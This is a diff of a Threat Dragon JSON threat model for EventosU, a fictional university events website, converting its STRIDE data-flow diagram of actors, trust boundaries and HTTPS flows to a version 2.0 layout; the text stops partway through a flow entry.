@@ -1,8 +1,10 @@
 {
+  "version": "2.0",
   "summary": {
     "title": "EventosU - Modelo de amenazas",
     "owner": "Joaquin Marroquin",
-    "description": "Modelo STRIDE por elemento y por flujo de EventosU (sitio web ficticio de eventos universitarios) en fase de diseño. Metodología: alcance, DFD, STRIDE, priorización impacto x probabilidad, respuesta y trazabilidad a ASVS y pipeline."
+    "description": "Modelo STRIDE por elemento y por flujo de EventosU (sitio web ficticio de eventos universitarios) en fase de diseño. Metodología: alcance, DFD, STRIDE, priorización impacto x probabilidad, respuesta y trazabilidad a ASVS y pipeline.",
+    "id": 0
   },
   "detail": {
     "contributors": [
@@ -16,2171 +18,2523 @@
         "thumbnail": "./public/content/images/thumbnail.stride.jpg",
         "diagramType": "STRIDE",
         "id": 0,
-        "diagramJson": {
-          "cells": [
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
+        "version": "2.0",
+        "cells": [
+          {
+            "position": {
+              "x": 10,
+              "y": 8
+            },
+            "size": {
+              "width": 260,
+              "height": 620
+            },
+            "attrs": {
+              "label": {
+                "text": "Internet / usuarios"
               },
-              "position": {
-                "x": 40,
-                "y": 40
-              },
-              "angle": 0,
-              "id": "7857802f-aa19-562b-8d7e-c10d59a8f429",
-              "z": 1,
-              "hasOpenThreats": false,
+              "body": {
+                "stroke": "#c0392b"
+              }
+            },
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -49,
+            "id": "49ca67de-e6df-5a11-9b84-6ab5b24966f1",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "Internet / usuarios",
               "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Visitante / Estudiante / Público"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
-              },
-              "position": {
-                "x": 40,
-                "y": 200
-              },
-              "angle": 0,
-              "id": "0d81eab1-f99f-593b-81c7-640b46cd77e8",
-              "z": 2,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Organizador"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
-              },
-              "position": {
-                "x": 40,
-                "y": 360
-              },
-              "angle": 0,
-              "id": "b7bf78fb-7bf6-5501-97ec-51bd59453f78",
-              "z": 3,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Administrador"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
-              },
-              "position": {
-                "x": 40,
-                "y": 520
-              },
-              "angle": 0,
-              "id": "f05fcd3c-d12f-5e6e-a12c-2cafca5227ea",
-              "z": 4,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Personal de Puerta"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Process",
-              "size": {
-                "width": 220,
-                "height": 130
-              },
-              "position": {
-                "x": 520,
-                "y": 250
-              },
-              "angle": 0,
-              "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66",
-              "z": 5,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "EventosU\n(sitio web + API + datos)"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              },
-              "handlesCardPayment": false
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
-              },
-              "position": {
-                "x": 1000,
-                "y": 60
-              },
-              "angle": 0,
-              "id": "5fa8eacb-6db2-572c-93a5-cb3b032e5a12",
-              "z": 6,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Microsoft Entra ID"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
-              },
-              "position": {
-                "x": 1000,
-                "y": 270
-              },
-              "angle": 0,
-              "id": "af4d6991-e60d-53ac-b55a-ece4369e45c2",
-              "z": 7,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Pasarela de pagos"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Actor",
-              "size": {
-                "width": 190,
-                "height": 70
-              },
-              "position": {
-                "x": 1000,
-                "y": 480
-              },
-              "angle": 0,
-              "id": "3ac9f8cc-9f17-548a-aa25-e62686740e5f",
-              "z": 8,
-              "hasOpenThreats": false,
-              "description": "",
-              "attrs": {
-                ".element-shape": {
-                  "class": "element-shape hasNoOpenThreats isInScope"
-                },
-                "text": {
-                  "text": "Servicio de correo"
-                },
-                ".element-text": {
-                  "class": "element-text hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "7857802f-aa19-562b-8d7e-c10d59a8f429"
-              },
-              "target": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "vertices": [],
-              "id": "69b366c8-7a2a-545c-99b2-3cde268dd8cc",
-              "z": 9,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F1 Catálogo, registro, inscripción, descarga de QR (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "0d81eab1-f99f-593b-81c7-640b46cd77e8"
-              },
-              "target": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "vertices": [],
-              "id": "f68d9ea0-c227-59d9-bae2-3de8efe5f065",
-              "z": 10,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F2 Eventos, afiches, exportar CSV de inscritos (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "b7bf78fb-7bf6-5501-97ec-51bd59453f78"
-              },
-              "target": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "vertices": [],
-              "id": "641b315d-33a3-59ca-a4bf-6c139c35edb2",
-              "z": 11,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F3 Gestión de usuarios y roles, reportes (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "f05fcd3c-d12f-5e6e-a12c-2cafca5227ea"
-              },
-              "target": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "vertices": [],
-              "id": "1d325d8e-ab26-5dee-9690-7463b1e41918",
-              "z": 12,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F4 Validar QR: válido / ya usado (HTTPS, JSON)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "target": {
-                "id": "5fa8eacb-6db2-572c-93a5-cb3b032e5a12"
-              },
-              "vertices": [],
-              "id": "7c37fd80-a103-5d96-9f2e-e6a766939746",
-              "z": 13,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F5 Login institucional OAuth 2.0 (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B4",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "target": {
-                "id": "af4d6991-e60d-53ac-b55a-ece4369e45c2"
-              },
-              "vertices": [],
-              "id": "655f8f22-f49e-5cc5-b9ac-1e6cf02d2a6f",
-              "z": 14,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F6 Sesión de pago / Webhook de pago (HTTPS, JSON)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B4",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
-              },
-              "target": {
-                "id": "3ac9f8cc-9f17-548a-aa25-e62686740e5f"
-              },
-              "vertices": [],
-              "id": "d7a3bad3-d2de-5830-95e4-c7f95bf34d3a",
-              "z": 15,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "L0F7 QR y restablecimiento de contraseña (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B4",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 10,
-                "y": 8
-              },
-              "target": {
-                "x": 10,
-                "y": 14
-              },
-              "vertices": [
-                {
-                  "x": 270,
-                  "y": 8
-                },
-                {
-                  "x": 270,
-                  "y": 628
-                },
-                {
-                  "x": 10,
-                  "y": 628
-                }
-              ],
-              "id": "49ca67de-e6df-5a11-9b84-6ab5b24966f1",
-              "z": 16,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "Internet / usuarios",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 470,
-                "y": 200
-              },
-              "target": {
-                "x": 470,
-                "y": 206
-              },
-              "vertices": [
-                {
-                  "x": 780,
-                  "y": 200
-                },
-                {
-                  "x": 780,
-                  "y": 450
-                },
-                {
-                  "x": 470,
-                  "y": 450
-                }
-              ],
-              "id": "2a696608-519b-52c1-8d15-c1ece7c5f65f",
-              "z": 17,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "Límite de EventosU",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
-            },
-            {
-              "type": "tm.Boundary",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": false,
-              "source": {
-                "x": 960,
-                "y": 8
-              },
-              "target": {
-                "x": 960,
-                "y": 14
-              },
-              "vertices": [
-                {
-                  "x": 1220,
-                  "y": 8
-                },
-                {
-                  "x": 1220,
-                  "y": 628
-                },
-                {
-                  "x": 960,
-                  "y": 628
-                }
-              ],
-              "id": "391d40b3-6334-556b-be7e-ef7155e59657",
-              "z": 18,
-              "labels": [
-                {
-                  "position": 0.06,
-                  "attrs": {
-                    "text": {
-                      "text": "Terceros",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "attrs": {}
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
             }
-          ]
-        },
-        "size": {
-          "height": 640,
-          "width": 1240
-        }
+          },
+          {
+            "position": {
+              "x": 470,
+              "y": 200
+            },
+            "size": {
+              "width": 310,
+              "height": 250
+            },
+            "attrs": {
+              "label": {
+                "text": "Límite de EventosU"
+              },
+              "body": {
+                "stroke": "#c0392b"
+              }
+            },
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -48,
+            "id": "2a696608-519b-52c1-8d15-c1ece7c5f65f",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "Límite de EventosU",
+              "description": "",
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
+            }
+          },
+          {
+            "position": {
+              "x": 960,
+              "y": 8
+            },
+            "size": {
+              "width": 260,
+              "height": 620
+            },
+            "attrs": {
+              "label": {
+                "text": "Terceros"
+              },
+              "body": {
+                "stroke": "#c0392b"
+              }
+            },
+            "visible": true,
+            "shape": "trust-boundary-box",
+            "zIndex": -47,
+            "id": "391d40b3-6334-556b-be7e-ef7155e59657",
+            "data": {
+              "type": "tm.BoundaryBox",
+              "name": "Terceros",
+              "description": "",
+              "isTrustBoundary": true,
+              "hasOpenThreats": false
+            }
+          },
+          {
+            "position": {
+              "x": 40,
+              "y": 40
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Visitante / Estudiante / Público"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 4,
+            "id": "7857802f-aa19-562b-8d7e-c10d59a8f429",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Visitante / Estudiante / Público",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 40,
+              "y": 200
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Organizador"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 5,
+            "id": "0d81eab1-f99f-593b-81c7-640b46cd77e8",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Organizador",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 40,
+              "y": 360
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Administrador"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 6,
+            "id": "b7bf78fb-7bf6-5501-97ec-51bd59453f78",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Administrador",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 40,
+              "y": 520
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Personal de Puerta"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 7,
+            "id": "f05fcd3c-d12f-5e6e-a12c-2cafca5227ea",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Personal de Puerta",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 520,
+              "y": 250
+            },
+            "size": {
+              "width": 220,
+              "height": 130
+            },
+            "attrs": {
+              "text": {
+                "text": "EventosU\n(sitio web + API + datos)"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "process",
+            "zIndex": 8,
+            "id": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66",
+            "data": {
+              "type": "tm.Process",
+              "name": "EventosU\n(sitio web + API + datos)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "handlesCardPayment": false,
+              "handlesGoodsOrServices": false,
+              "isWebApplication": false,
+              "privilegeLevel": ""
+            }
+          },
+          {
+            "position": {
+              "x": 1000,
+              "y": 60
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Microsoft Entra ID"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 9,
+            "id": "5fa8eacb-6db2-572c-93a5-cb3b032e5a12",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Microsoft Entra ID",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 1000,
+              "y": 270
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Pasarela de pagos"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 10,
+            "id": "af4d6991-e60d-53ac-b55a-ece4369e45c2",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Pasarela de pagos",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 1000,
+              "y": 480
+            },
+            "size": {
+              "width": 190,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Servicio de correo"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 11,
+            "id": "3ac9f8cc-9f17-548a-aa25-e62686740e5f",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Servicio de correo",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 12,
+            "connector": "smooth",
+            "id": "69b366c8-7a2a-545c-99b2-3cde268dd8cc",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F1 Catálogo, registro, inscripción, descarga de QR (HTTPS)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F1 Catálogo, registro, inscripción, descarga de QR (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "7857802f-aa19-562b-8d7e-c10d59a8f429"
+            },
+            "target": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 13,
+            "connector": "smooth",
+            "id": "f68d9ea0-c227-59d9-bae2-3de8efe5f065",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F2 Eventos, afiches, exportar CSV de inscritos (HTTPS)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F2 Eventos, afiches, exportar CSV de inscritos (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "0d81eab1-f99f-593b-81c7-640b46cd77e8"
+            },
+            "target": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 14,
+            "connector": "smooth",
+            "id": "641b315d-33a3-59ca-a4bf-6c139c35edb2",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F3 Gestión de usuarios y roles, reportes (HTTPS)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F3 Gestión de usuarios y roles, reportes (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "b7bf78fb-7bf6-5501-97ec-51bd59453f78"
+            },
+            "target": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 15,
+            "connector": "smooth",
+            "id": "1d325d8e-ab26-5dee-9690-7463b1e41918",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F4 Validar QR: válido / ya usado (HTTPS, JSON)",
+              "description": "Cruza: B1→B2",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F4 Validar QR: válido / ya usado (HTTPS, JSON)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "f05fcd3c-d12f-5e6e-a12c-2cafca5227ea"
+            },
+            "target": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 16,
+            "connector": "smooth",
+            "id": "7c37fd80-a103-5d96-9f2e-e6a766939746",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F5 Login institucional OAuth 2.0 (HTTPS)",
+              "description": "Cruza: B2→B4",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F5 Login institucional OAuth 2.0 (HTTPS)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "target": {
+              "cell": "5fa8eacb-6db2-572c-93a5-cb3b032e5a12"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 17,
+            "connector": "smooth",
+            "id": "655f8f22-f49e-5cc5-b9ac-1e6cf02d2a6f",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F6 Sesión de pago / Webhook de pago (HTTPS, JSON)",
+              "description": "Cruza: B2→B4",
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "protocol": "HTTPS",
+              "isEncrypted": true,
+              "isPublicNetwork": true,
+              "isBidirectional": false,
+              "hasOpenThreats": false,
+              "threats": [],
+              "isTrustBoundary": false
+            },
+            "labels": [
+              {
+                "position": 0.5,
+                "attrs": {
+                  "label": {
+                    "text": "L0F6 Sesión de pago / Webhook de pago (HTTPS, JSON)"
+                  }
+                }
+              }
+            ],
+            "source": {
+              "cell": "7bf8d2af-10c7-52da-a9db-0bfd79ad8d66"
+            },
+            "target": {
+              "cell": "af4d6991-e60d-53ac-b55a-ece4369e45c2"
+            },
+            "vertices": []
+          },
+          {
+            "shape": "flow",
+            "attrs": {
+              "line": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "targetMarker": {
+                  "name": "block"
+                },
+                "sourceMarker": {
+                  "name": ""
+                },
+                "strokeDasharray": null
+              }
+            },
+            "width": 200,
+            "height": 100,
+            "zIndex": 18,
+            "connector": "smooth",
+            "id": "d7a3bad3-d2de-5830-95e4-c7f95bf34d3a",
+            "data": {
+              "type": "tm.Flow",
+              "name": "L0F7 QR y restablecimiento de contraseña (HTTPS)",
+              "description": "Cruza: B2→B4",
+              "outOfScope": false,
